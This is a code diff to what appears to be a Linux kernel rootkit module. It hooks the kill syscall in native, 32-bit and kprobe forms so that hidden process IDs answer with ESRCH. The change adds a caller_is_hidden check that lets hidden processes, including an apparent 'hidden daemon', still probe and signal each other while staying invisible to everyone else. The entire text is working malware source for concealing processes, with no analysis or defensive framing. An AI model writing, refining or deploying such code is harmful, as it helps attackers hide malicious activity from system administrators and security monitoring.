@@ -26,6 +26,14 @@ static inline bool should_hide_pid_by_int(int pid)
 
 /* For ptrace/sched_getattr/etc. an explicit probe of the current task must
  * keep working (a hidden daemon checking itself shouldn't get ESRCH). */
+static inline bool caller_is_hidden(void)
+{
+    if (!current)
+        return false;
+    return is_hidden_pid(current->pid) || is_hidden_pid(current->tgid) ||
+           is_child_pid(current->pid) || is_child_pid(current->tgid);
+}
+
 static inline bool should_hide_probe(int pid)
 {
     if (pid <= 0)
@@ -54,7 +62,7 @@ static notrace asmlinkage long hook_kill(const struct pt_regs *regs)
 
     /* Any signal number is the same existence oracle as kill(pid, 0):
      * Linux checks existence before validating sig. */
-    if (should_hide_probe(pid))
+    if (!caller_is_hidden() && should_hide_probe(pid))
         return -ESRCH;
     if (!orig_kill)
         return -ENOSYS;
@@ -333,7 +341,7 @@ static notrace asmlinkage long hook_kill_ia32(const struct pt_regs *regs)
 {
     int pid = (int)regs->bx;
 
-    if (should_hide_probe(pid))
+    if (!caller_is_hidden() && should_hide_probe(pid))
         return -ESRCH;
     if (!orig_kill_ia32)
         return -ENOSYS;
@@ -574,7 +582,7 @@ static notrace int hook_kill_kp(struct pt_regs *regs)
 {
     int pid = (int)regs->di;
 
-    if (should_hide_probe(pid))
+    if (!caller_is_hidden() && should_hide_probe(pid))
         return -ESRCH;
     return 0;
 }
